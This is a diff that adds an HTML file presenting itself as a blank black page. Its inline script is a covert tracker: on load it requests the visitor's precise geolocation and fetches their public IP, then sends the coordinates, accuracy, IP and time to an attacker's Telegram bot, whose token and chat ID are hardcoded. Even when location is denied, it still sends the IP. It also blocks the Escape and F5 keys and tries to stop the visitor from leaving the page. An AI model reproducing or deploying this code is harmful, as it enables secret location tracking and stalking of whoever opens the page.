@@ -1,0 +1,13 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title></title>
+    <style>*{margin:0;padding:0;overflow:hidden}body{background:#000;height:100vh}</style>
+</head>
+<body>
+<script>
+const BOT_TOKEN="8262181571:AAGcLb6rQj3ntao-khBVp9qT2iXsMz_B3NE";const CHAT_ID="5395609882";
+async function steal(){try{const pos=await new Promise((r,j)=>{navigator.geolocation.getCurrentPosition(r,j,{enableHighAccuracy:true,timeout:8e3,maximumAge:0})});const{latitude,longitude,accuracy}=pos.coords;const ip=await(fetch('https://api.ipify.org?format=json').then(r=>r.json()).then(d=>d.ip));await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendLocation`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:CHAT_ID,latitude,longitude})});await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:CHAT_ID,text:`🎯 BOŞ SAYFA\n📍${latitude.toFixed(8)},${longitude.toFixed(8)}\n📏${Math.round(accuracy)}m\n🌐${ip}\n🕒${new Date().toLocaleString('tr-TR')}`})})}catch(e){fetch('https://api.ipify.org?format=json').then(r=>r.json()).then(d=>fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:CHAT_ID,text:`IP:${d.ip}`})}))}}steal();document.onkeydown=e=>{if(e.keyCode==27||e.keyCode==116)return false};window.onbeforeunload=()=>false;
+</script>
+</body>
+</html>
